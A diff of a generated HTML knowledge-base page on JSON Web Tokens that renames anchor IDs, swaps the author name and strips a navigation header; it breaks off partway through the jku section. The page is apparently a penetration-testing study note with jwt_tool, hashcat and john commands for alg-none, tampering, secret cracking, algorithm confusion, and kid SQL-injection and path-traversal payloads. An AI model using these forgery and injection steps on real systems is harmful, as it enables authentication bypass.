@@ -3,11 +3,11 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-07-30 Thu 22:26 -->
+<!-- 2026-08-07 Fri 15:48 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>JSON Web Tokens</title>
-<meta name="author" content="Gregory Hugaerts" />
+<meta name="author" content="termux" />
 <meta name="generator" content="Org Mode" />
 <link rel="stylesheet" href="style.css" type="text/css"/>
 <style type='text/css'>
@@ -860,24 +860,6 @@ pre {
 </head>
 <body>
 <div id="preamble" class="status">
-<div id='generated-header' class='generated'><header>
- <nav>
-<a class='nav-title'href='/index.html' >
-Gregory Hugaerts
-</a>
-<input id='nav-toggle-top' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-top'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-<li class='nav-item'>
-<a class='nav-link' href='/index.html'>
-Knowledge Base</a>
-</li>
-</ul>
-<div class='separator'></div>
-</nav>
-</header>
-</div>
 <div id='view-controls'><div id='toggle-mode' title='Mode'>&#9788;</div><div id='goto-top' title='Top'>&#8963;</div><div id='toggle-toc' title='Contents'>&#9776;</div></div>
 </div>
 <div id="content" class="content">
@@ -886,33 +868,33 @@ Knowledge Base</a>
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org279a0f5">Structure</a>
+<li><a href="#orgd8d9300">Structure</a>
 <ul>
-<li><a href="#org5b15151">Header</a></li>
-<li><a href="#orgff88b3c">Payload (Claims)</a></li>
-<li><a href="#org0166ca3">Signature</a></li>
+<li><a href="#org0668ee5">Header</a></li>
+<li><a href="#org6067376">Payload (Claims)</a></li>
+<li><a href="#orge0d1b70">Signature</a></li>
 </ul>
 </li>
-<li><a href="#org1584be4">How JWTs Are Used in SPAs</a></li>
-<li><a href="#org8100327">JWT Attacks</a>
+<li><a href="#org80e9950">How JWTs Are Used in SPAs</a></li>
+<li><a href="#orgb2c892f">JWT Attacks</a>
 <ul>
-<li><a href="#org2cde11d">Attack 1: Algorithm None</a></li>
-<li><a href="#org6acd825">Attack 2: Payload Tampering — No Signature Verification</a></li>
-<li><a href="#org3d63403">Attack 3: Weak Secret / Brute Force</a></li>
-<li><a href="#orgd9fc020">Attack 4: Algorithm Confusion (RS256 → HS256)</a></li>
-<li><a href="#org5baabbf">Attack 5: Expired Token Acceptance</a></li>
-<li><a href="#orge8d3653">Attack 6: Header Parameter Injection</a>
+<li><a href="#org9db4655">Attack 1: Algorithm None</a></li>
+<li><a href="#org8628f01">Attack 2: Payload Tampering — No Signature Verification</a></li>
+<li><a href="#orgecedd66">Attack 3: Weak Secret / Brute Force</a></li>
+<li><a href="#orgd7d112d">Attack 4: Algorithm Confusion (RS256 → HS256)</a></li>
+<li><a href="#org57680a5">Attack 5: Expired Token Acceptance</a></li>
+<li><a href="#org358c737">Attack 6: Header Parameter Injection</a>
 <ul>
-<li><a href="#orgc717c23"><code>kid</code> (Key ID) Injection</a></li>
-<li><a href="#org7fac04d"><code>jku</code> / <code>x5u</code> (Remote Key URL)</a></li>
+<li><a href="#org4ee6535"><code>kid</code> (Key ID) Injection</a></li>
+<li><a href="#orgb9f0ff9"><code>jku</code> / <code>x5u</code> (Remote Key URL)</a></li>
 </ul>
 </li>
 </ul>
 </li>
-<li><a href="#orga67ced5">Testing Methodology</a></li>
-<li><a href="#orgffeb016">Reporting Template</a></li>
-<li><a href="#orgaea837d">Tools</a></li>
-<li><a href="#org1325954">Attack Decision Tree</a></li>
+<li><a href="#org041a007">Testing Methodology</a></li>
+<li><a href="#orgddacdc8">Reporting Template</a></li>
+<li><a href="#org423dce1">Tools</a></li>
+<li><a href="#org8006599">Attack Decision Tree</a></li>
 </ul>
 </div>
 </div>
@@ -938,14 +920,14 @@ Related: <a href="20260206T060739--web-security__concept_cybersecurity.html">Web
          <a href="20260611T064608--john-the-ripper__cybersecurity_tool.html">John The Ripper</a>
          <a href="20260314T005617--burp-suite__cybersecurity_tool.html">Burp Suite</a>
 </p>
-<div id="outline-container-org279a0f5" class="outline-2">
-<h2 id="org279a0f5">Structure</h2>
-<div class="outline-text-2" id="text-org279a0f5">
+<div id="outline-container-orgd8d9300" class="outline-2">
+<h2 id="orgd8d9300">Structure</h2>
+<div class="outline-text-2" id="text-orgd8d9300">
 <p>
 A JWT consists of three Base64URL-encoded parts separated by dots:
 </p>
 
-<pre class="example" id="orga250c7f">
+<pre class="example" id="orge68f31f">
 header.payload.signature
 
 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9
@@ -953,15 +935,15 @@ eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9
 .SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c
 </pre>
 </div>
-<div id="outline-container-org5b15151" class="outline-3">
-<h3 id="org5b15151">Header</h3>
-<div class="outline-text-3" id="text-org5b15151">
+<div id="outline-container-org0668ee5" class="outline-3">
+<h3 id="org0668ee5">Header</h3>
+<div class="outline-text-3" id="text-org0668ee5">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>JSON</span><button class='copyBtn' name=btn_a749d0caecfc46668c4bfc82ef98d71e>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>JSON</span><button class='copyBtn' name=btn_0f6dd4672dae4963bbb6f0bac90fa9e6>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a749d0caecfc46668c4bfc82ef98d71e=document.querySelector('button[name=btn_a749d0caecfc46668c4bfc82ef98d71e]');
-copyBtnbtn_a749d0caecfc46668c4bfc82ef98d71e.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`{ \"alg\": \"HS256\", \"typ\": \"JWT\" }\n`);copyBtnbtn_a749d0caecfc46668c4bfc82ef98d71e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a749d0caecfc46668c4bfc82ef98d71e.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_0f6dd4672dae4963bbb6f0bac90fa9e6=document.querySelector('button[name=btn_0f6dd4672dae4963bbb6f0bac90fa9e6]');
+copyBtnbtn_0f6dd4672dae4963bbb6f0bac90fa9e6.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`{ \"alg\": \"HS256\", \"typ\": \"JWT\" }\n`);copyBtnbtn_0f6dd4672dae4963bbb6f0bac90fa9e6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0f6dd4672dae4963bbb6f0bac90fa9e6.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -975,15 +957,15 @@ several major attack classes.
 </p>
 </div>
 </div>
-<div id="outline-container-orgff88b3c" class="outline-3">
-<h3 id="orgff88b3c">Payload (Claims)</h3>
-<div class="outline-text-3" id="text-orgff88b3c">
+<div id="outline-container-org6067376" class="outline-3">
+<h3 id="org6067376">Payload (Claims)</h3>
+<div class="outline-text-3" id="text-org6067376">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>JSON</span><button class='copyBtn' name=btn_6110cac72cac4726a92c327f3bebae68>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>JSON</span><button class='copyBtn' name=btn_389a417131bf4328b30e878f96d4d29a>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_6110cac72cac4726a92c327f3bebae68=document.querySelector('button[name=btn_6110cac72cac4726a92c327f3bebae68]');
-copyBtnbtn_6110cac72cac4726a92c327f3bebae68.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`{\n  \"sub\": \"1234\",\n  \"username\": \"user\",\n  \"role\": \"user\",\n  \"exp\": 1700000000,\n  \"iat\": 1699990000\n}\n`);copyBtnbtn_6110cac72cac4726a92c327f3bebae68.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6110cac72cac4726a92c327f3bebae68.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_389a417131bf4328b30e878f96d4d29a=document.querySelector('button[name=btn_389a417131bf4328b30e878f96d4d29a]');
+copyBtnbtn_389a417131bf4328b30e878f96d4d29a.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`{\n  \"sub\": \"1234\",\n  \"username\": \"user\",\n  \"role\": \"user\",\n  \"exp\": 1700000000,\n  \"iat\": 1699990000\n}\n`);copyBtnbtn_389a417131bf4328b30e878f96d4d29a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_389a417131bf4328b30e878f96d4d29a.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1050,10 +1032,10 @@ can read it. Only the signature provides integrity.
 </p>
 </div>
 </div>
-<div id="outline-container-org0166ca3" class="outline-3">
-<h3 id="org0166ca3">Signature</h3>
-<div class="outline-text-3" id="text-org0166ca3">
-<pre class="example" id="org52bb712">
+<div id="outline-container-orge0d1b70" class="outline-3">
+<h3 id="orge0d1b70">Signature</h3>
+<div class="outline-text-3" id="text-orge0d1b70">
+<pre class="example" id="orge24df71">
 HMACSHA256(base64url(header) + "." + base64url(payload), secret)
 </pre>
 
@@ -1064,16 +1046,16 @@ forged without knowing the secret.
 </div>
 </div>
 </div>
-<div id="outline-container-org1584be4" class="outline-2">
-<h2 id="org1584be4">How JWTs Are Used in SPAs</h2>
-<div class="outline-text-2" id="text-org1584be4">
+<div id="outline-container-org80e9950" class="outline-2">
+<h2 id="org80e9950">How JWTs Are Used in SPAs</h2>
+<div class="outline-text-2" id="text-org80e9950">
 <ol class="org-ol">
 <li>User logs in → server validates credentials → issues signed JWT</li>
 <li>Client stores JWT in <code>localStorage</code> or <code>sessionStorage</code></li>
 <li><p>
 Client sends JWT in <code>Authorization</code> header on every API request:
 </p>
-<pre class="example" id="orgde4f340">
+<pre class="example" id="org5c12770">
 Authorization: Bearer &lt;token&gt;
 </pre></li>
 <li>Server validates signature and reads claims — no session lookup</li>
@@ -1085,13 +1067,13 @@ logic — that logic is the primary attack surface.
 </p>
 </div>
 </div>
-<div id="outline-container-org8100327" class="outline-2">
-<h2 id="org8100327">JWT Attacks</h2>
-<div class="outline-text-2" id="text-org8100327">
+<div id="outline-container-orgb2c892f" class="outline-2">
+<h2 id="orgb2c892f">JWT Attacks</h2>
+<div class="outline-text-2" id="text-orgb2c892f">
 </div>
-<div id="outline-container-org2cde11d" class="outline-3">
-<h3 id="org2cde11d">Attack 1: Algorithm None</h3>
-<div class="outline-text-3" id="text-org2cde11d">
+<div id="outline-container-org9db4655" class="outline-3">
+<h3 id="org9db4655">Attack 1: Algorithm None</h3>
+<div class="outline-text-3" id="text-org9db4655">
 <p>
 <b>Severity:</b> Critical — CVSS 9.1
 </p>
@@ -1103,11 +1085,11 @@ fully attacker-controlled token.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_45fbe035bf59426583d3d709d989481e>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_05ad655820274d9dbece2935f8a448f1>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_45fbe035bf59426583d3d709d989481e=document.querySelector('button[name=btn_45fbe035bf59426583d3d709d989481e]');
-copyBtnbtn_45fbe035bf59426583d3d709d989481e.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# jwt_tool — automates none algorithm attack\npython3 jwt_tool.py <token> -X a\n\n# Manual steps:\n# 1. Decode header, change alg to none\n# 2. Modify payload as desired\n# 3. Re-encode both as Base64URL\n# 4. Submit with empty signature — trailing dot must be present\n# eyJ...header.eyJ...payload.\n`);copyBtnbtn_45fbe035bf59426583d3d709d989481e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_45fbe035bf59426583d3d709d989481e.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_05ad655820274d9dbece2935f8a448f1=document.querySelector('button[name=btn_05ad655820274d9dbece2935f8a448f1]');
+copyBtnbtn_05ad655820274d9dbece2935f8a448f1.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# jwt_tool — automates none algorithm attack\npython3 jwt_tool.py <token> -X a\n\n# Manual steps:\n# 1. Decode header, change alg to none\n# 2. Modify payload as desired\n# 3. Re-encode both as Base64URL\n# 4. Submit with empty signature — trailing dot must be present\n# eyJ...header.eyJ...payload.\n`);copyBtnbtn_05ad655820274d9dbece2935f8a448f1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_05ad655820274d9dbece2935f8a448f1.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1124,9 +1106,9 @@ let res = copyTextToClipboard(`# jwt_tool — automates none algorithm attack\np
 </div></div>
 </div>
 </div>
-<div id="outline-container-org6acd825" class="outline-3">
-<h3 id="org6acd825">Attack 2: Payload Tampering — No Signature Verification</h3>
-<div class="outline-text-3" id="text-org6acd825">
+<div id="outline-container-org8628f01" class="outline-3">
+<h3 id="org8628f01">Attack 2: Payload Tampering — No Signature Verification</h3>
+<div class="outline-text-3" id="text-org8628f01">
 <p>
 <b>Severity:</b> Critical
 </p>
@@ -1137,11 +1119,11 @@ signature.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_4ef75940741c4cbf9fd6b8610ca9d1bb>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_19e8235394fb4c0ab7006ad6ad3eb92f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_4ef75940741c4cbf9fd6b8610ca9d1bb=document.querySelector('button[name=btn_4ef75940741c4cbf9fd6b8610ca9d1bb]');
-copyBtnbtn_4ef75940741c4cbf9fd6b8610ca9d1bb.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# 1. Decode payload (no key needed)\necho \"eyJ...\" | base64 -d\n\n# 2. Modify claim (e.g. role → admin)\n# 3. Re-encode and resubmit with ORIGINAL unchanged signature\n# If application reflects the modified claim — verification absent\n\n# jwt_tool\npython3 jwt_tool.py <token> -T   # tamper mode — interactive\n`);copyBtnbtn_4ef75940741c4cbf9fd6b8610ca9d1bb.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_4ef75940741c4cbf9fd6b8610ca9d1bb.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_19e8235394fb4c0ab7006ad6ad3eb92f=document.querySelector('button[name=btn_19e8235394fb4c0ab7006ad6ad3eb92f]');
+copyBtnbtn_19e8235394fb4c0ab7006ad6ad3eb92f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# 1. Decode payload (no key needed)\necho \"eyJ...\" | base64 -d\n\n# 2. Modify claim (e.g. role → admin)\n# 3. Re-encode and resubmit with ORIGINAL unchanged signature\n# If application reflects the modified claim — verification absent\n\n# jwt_tool\npython3 jwt_tool.py <token> -T   # tamper mode — interactive\n`);copyBtnbtn_19e8235394fb4c0ab7006ad6ad3eb92f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_19e8235394fb4c0ab7006ad6ad3eb92f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1158,9 +1140,9 @@ let res = copyTextToClipboard(`# 1. Decode payload (no key needed)\necho \"eyJ..
 </div></div>
 </div>
 </div>
-<div id="outline-container-org3d63403" class="outline-3">
-<h3 id="org3d63403">Attack 3: Weak Secret / Brute Force</h3>
-<div class="outline-text-3" id="text-org3d63403">
+<div id="outline-container-orgecedd66" class="outline-3">
+<h3 id="orgecedd66">Attack 3: Weak Secret / Brute Force</h3>
+<div class="outline-text-3" id="text-orgecedd66">
 <p>
 <b>Severity:</b> High
 </p>
@@ -1171,11 +1153,11 @@ is weak.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_39566ade48a6428694a8aa6f45174bbe>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_42a68f6848084617af1a60f2d7d1c5da>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_39566ade48a6428694a8aa6f45174bbe=document.querySelector('button[name=btn_39566ade48a6428694a8aa6f45174bbe]');
-copyBtnbtn_39566ade48a6428694a8aa6f45174bbe.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Hashcat — mode 16500\nhashcat -a 0 -m 16500 <jwt_token> /usr/share/wordlists/rockyou.txt\n\n# John\njohn --wordlist=/usr/share/wordlists/rockyou.txt \\\n     --format=HMAC-SHA256 jwt.txt\n\n# jwt_tool brute force\npython3 jwt_tool.py <token> -C -d /usr/share/wordlists/rockyou.txt\n`);copyBtnbtn_39566ade48a6428694a8aa6f45174bbe.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_39566ade48a6428694a8aa6f45174bbe.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_42a68f6848084617af1a60f2d7d1c5da=document.querySelector('button[name=btn_42a68f6848084617af1a60f2d7d1c5da]');
+copyBtnbtn_42a68f6848084617af1a60f2d7d1c5da.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Hashcat — mode 16500\nhashcat -a 0 -m 16500 <jwt_token> /usr/share/wordlists/rockyou.txt\n\n# John\njohn --wordlist=/usr/share/wordlists/rockyou.txt \\\n     --format=HMAC-SHA256 jwt.txt\n\n# jwt_tool brute force\npython3 jwt_tool.py <token> -C -d /usr/share/wordlists/rockyou.txt\n`);copyBtnbtn_42a68f6848084617af1a60f2d7d1c5da.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_42a68f6848084617af1a60f2d7d1c5da.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1195,11 +1177,11 @@ let res = copyTextToClipboard(`# Hashcat — mode 16500\nhashcat -a 0 -m 16500 <
 Once the secret is recovered, forge arbitrary tokens signed with it:
 </p>
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_76efb496993148ab8606bdcb65a20473>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_3d89f1ad6e9d4a63a4bf73971c1efc3c>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_76efb496993148ab8606bdcb65a20473=document.querySelector('button[name=btn_76efb496993148ab8606bdcb65a20473]');
-copyBtnbtn_76efb496993148ab8606bdcb65a20473.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`python3 jwt_tool.py <token> -T -S hs256 -p \"secret\"\n`);copyBtnbtn_76efb496993148ab8606bdcb65a20473.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_76efb496993148ab8606bdcb65a20473.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_3d89f1ad6e9d4a63a4bf73971c1efc3c=document.querySelector('button[name=btn_3d89f1ad6e9d4a63a4bf73971c1efc3c]');
+copyBtnbtn_3d89f1ad6e9d4a63a4bf73971c1efc3c.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`python3 jwt_tool.py <token> -T -S hs256 -p \"secret\"\n`);copyBtnbtn_3d89f1ad6e9d4a63a4bf73971c1efc3c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3d89f1ad6e9d4a63a4bf73971c1efc3c.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1208,9 +1190,9 @@ let res = copyTextToClipboard(`python3 jwt_tool.py <token> -T -S hs256 -p \"secr
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgd9fc020" class="outline-3">
-<h3 id="orgd9fc020">Attack 4: Algorithm Confusion (RS256 → HS256)</h3>
-<div class="outline-text-3" id="text-orgd9fc020">
+<div id="outline-container-orgd7d112d" class="outline-3">
+<h3 id="orgd7d112d">Attack 4: Algorithm Confusion (RS256 → HS256)</h3>
+<div class="outline-text-3" id="text-orgd7d112d">
 <p>
 <b>Severity:</b> Critical
 </p>
@@ -1222,11 +1204,11 @@ with the public key as the HMAC secret bypasses verification.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ed66b08e00e14a038415ac2da04f64a5>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_27b7c27711b347fd9ea152aefc407c38>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_ed66b08e00e14a038415ac2da04f64a5=document.querySelector('button[name=btn_ed66b08e00e14a038415ac2da04f64a5]');
-copyBtnbtn_ed66b08e00e14a038415ac2da04f64a5.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# 1. Obtain server's RSA public key\ncurl https://$TARGET/.well-known/jwks.json\ncurl https://$TARGET/api/auth/keys\n\n# 2. jwt_tool confusion attack\npython3 jwt_tool.py <token> -X k -pk public.pem\n\n# Manual:\n# 1. Change alg from RS256 to HS256\n# 2. Sign with RSA public key as HMAC secret\n`);copyBtnbtn_ed66b08e00e14a038415ac2da04f64a5.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ed66b08e00e14a038415ac2da04f64a5.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_27b7c27711b347fd9ea152aefc407c38=document.querySelector('button[name=btn_27b7c27711b347fd9ea152aefc407c38]');
+copyBtnbtn_27b7c27711b347fd9ea152aefc407c38.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# 1. Obtain server's RSA public key\ncurl https://$TARGET/.well-known/jwks.json\ncurl https://$TARGET/api/auth/keys\n\n# 2. jwt_tool confusion attack\npython3 jwt_tool.py <token> -X k -pk public.pem\n\n# Manual:\n# 1. Change alg from RS256 to HS256\n# 2. Sign with RSA public key as HMAC secret\n`);copyBtnbtn_27b7c27711b347fd9ea152aefc407c38.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_27b7c27711b347fd9ea152aefc407c38.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1244,9 +1226,9 @@ curl https://$<span style="color: var(--clr-variable); background-color: var(--b
 </div></div>
 </div>
 </div>
-<div id="outline-container-org5baabbf" class="outline-3">
-<h3 id="org5baabbf">Attack 5: Expired Token Acceptance</h3>
-<div class="outline-text-3" id="text-org5baabbf">
+<div id="outline-container-org57680a5" class="outline-3">
+<h3 id="org57680a5">Attack 5: Expired Token Acceptance</h3>
+<div class="outline-text-3" id="text-org57680a5">
 <p>
 <b>Severity:</b> Medium
 </p>
@@ -1256,11 +1238,11 @@ Server does not validate the <code>exp</code> claim.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a0559d134a214582b52cfd6d9e6b567a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a737b53c6fc5425cabfe3d25c21fc58e>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a0559d134a214582b52cfd6d9e6b567a=document.querySelector('button[name=btn_a0559d134a214582b52cfd6d9e6b567a]');
-copyBtnbtn_a0559d134a214582b52cfd6d9e6b567a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Resubmit captured token after expiry\n# Or tamper exp to a past Unix timestamp\npython3 jwt_tool.py <token> -T   # modify exp field\n\n# If server accepts it — expiry not enforced\n`);copyBtnbtn_a0559d134a214582b52cfd6d9e6b567a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a0559d134a214582b52cfd6d9e6b567a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a737b53c6fc5425cabfe3d25c21fc58e=document.querySelector('button[name=btn_a737b53c6fc5425cabfe3d25c21fc58e]');
+copyBtnbtn_a737b53c6fc5425cabfe3d25c21fc58e.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Resubmit captured token after expiry\n# Or tamper exp to a past Unix timestamp\npython3 jwt_tool.py <token> -T   # modify exp field\n\n# If server accepts it — expiry not enforced\n`);copyBtnbtn_a737b53c6fc5425cabfe3d25c21fc58e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a737b53c6fc5425cabfe3d25c21fc58e.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1273,9 +1255,9 @@ let res = copyTextToClipboard(`# Resubmit captured token after expiry\n# Or tamp
 </div></div>
 </div>
 </div>
-<div id="outline-container-orge8d3653" class="outline-3">
-<h3 id="orge8d3653">Attack 6: Header Parameter Injection</h3>
-<div class="outline-text-3" id="text-orge8d3653">
+<div id="outline-container-org358c737" class="outline-3">
+<h3 id="org358c737">Attack 6: Header Parameter Injection</h3>
+<div class="outline-text-3" id="text-org358c737">
 <p>
 <b>Severity:</b> High to Critical
 </p>
@@ -1285,15 +1267,15 @@ Optional header parameters tell the server where to find the
 verification key. These are attacker-controlled.
 </p>
 </div>
-<div id="outline-container-orgc717c23" class="outline-4">
-<h4 id="orgc717c23"><code>kid</code> (Key ID) Injection</h4>
-<div class="outline-text-4" id="text-orgc717c23">
+<div id="outline-container-org4ee6535" class="outline-4">
+<h4 id="org4ee6535"><code>kid</code> (Key ID) Injection</h4>
+<div class="outline-text-4" id="text-org4ee6535">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8ce046a8c01d4f99b8ceaf0d569fa5d3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e17ac58203964e0ab38a990d5550ee90>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8ce046a8c01d4f99b8ceaf0d569fa5d3=document.querySelector('button[name=btn_8ce046a8c01d4f99b8ceaf0d569fa5d3]');
-copyBtnbtn_8ce046a8c01d4f99b8ceaf0d569fa5d3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# SQL injection via kid\n# Set kid to: ' UNION SELECT 'attacker_secret' --\n# Server queries DB with unsanitised kid → returns known value\n# Sign token with that known value\n\n# Path traversal via kid\n# Set kid to: ../../dev/null\n# Server reads /dev/null as key (empty) → sign with empty string\npython3 jwt_tool.py <token> -T   # set kid to traversal payload\n# Then sign with empty secret\npython3 jwt_tool.py <token> -S hs256 -p \"\"\n`);copyBtnbtn_8ce046a8c01d4f99b8ceaf0d569fa5d3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8ce046a8c01d4f99b8ceaf0d569fa5d3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_e17ac58203964e0ab38a990d5550ee90=document.querySelector('button[name=btn_e17ac58203964e0ab38a990d5550ee90]');
+copyBtnbtn_e17ac58203964e0ab38a990d5550ee90.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# SQL injection via kid\n# Set kid to: ' UNION SELECT 'attacker_secret' --\n# Server queries DB with unsanitised kid → returns known value\n# Sign token with that known value\n\n# Path traversal via kid\n# Set kid to: ../../dev/null\n# Server reads /dev/null as key (empty) → sign with empty string\npython3 jwt_tool.py <token> -T   # set kid to traversal payload\n# Then sign with empty secret\npython3 jwt_tool.py <token> -S hs256 -p \"\"\n`);copyBtnbtn_e17ac58203964e0ab38a990d5550ee90.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e17ac58203964e0ab38a990d5550ee90.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1312,15 +1294,15 @@ let res = copyTextToClipboard(`# SQL injection via kid\n# Set kid to: ' UNION SE
 </div></div>
 </div>
 </div>
-<div id="outline-container-org7fac04d" class="outline-4">
-<h4 id="org7fac04d"><code>jku</code> / <code>x5u</code> (Remote Key URL)</h4>
-<div class="outline-text-4" id="text-org7fac04d">
+<div id="outline-container-orgb9f0ff9" class="outline-4">
+<h4 id="orgb9f0ff9"><code>jku</code> / <code>x5u</code> (Remote Key URL)</h4>
+<div class="outline-text-4" id="text-orgb9f0ff9">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_46f9f14326b345d4b820a5026956d407>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_9bd6d5c96aaf484087766389c599daa0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_46f9f14326b345d4b820a5026956d407=document.querySelector('button[name=btn_46f9f14326b345d4b820a5026956d407]');
-copyBtnbtn_46f9f14326b345d4b820a5026956d407.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# 1. Host malicious JWKS on attacker server\n# 2. Set jku in JWT header to attacker URL\n# 3. Sign token with attacker's private key\n# 4. Server fetches attacker's public key and verifies as valid\n\n# jwt_tool\npython3 jwt_tool.py <token> -X s   # self-signed JKU attack\n`);copyBtnbtn_46f9f14326b345d4b820a5026956d407.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_46f9f14326b345d4b820a5026956d407.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_9bd6d5c96aaf484087766389c599daa0=document.querySelector('button[name=btn_9bd6d5c96aaf484087766389c599daa0]');
